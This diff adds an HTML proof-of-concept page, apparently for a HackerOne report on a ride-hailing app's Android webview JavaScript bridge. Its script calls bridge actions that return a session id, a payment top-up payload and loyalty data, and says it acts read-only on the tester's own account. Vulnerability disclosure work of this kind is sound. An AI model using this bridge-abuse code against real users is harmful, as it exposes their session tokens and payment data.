@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>bridge-escalation-poc</title></head>
+<body>
+<p>PoC: bridge escalation test — elcaucano — HackerOne. Read-only actions only, own account.</p>
+<script>
+// Called when the K1 webview (indrive://webdialog?url=...) loads this page.
+// Tests READ-ONLY bridge actions present in 5.197.0 (2096) that were NOT in the
+// original #3760071/#4191686 reports (logout/copy/share/camera/toast).
+function post(action, data) {
+  try {
+    window.Android.postMessage(JSON.stringify({ action: action, data: data || {} }));
+  } catch (e) { document.title = "ERR:" + e; }
+}
+// 1. session id disclosure
+post("get_shield_session_id");
+// 2. top-up payload (payment) — read-only
+post("get_topup_payload");
+// 3. loyalty screen fetch — read-only
+post("request_get_loyalty_screen", { request_id: "poc-1" });
+// 4. baseline: confirm bridge reachable
+post("toast", { message: "BRIDGE-REACHABLE-PoC-2026-12-23" });
+</script>
+</body>
+</html>
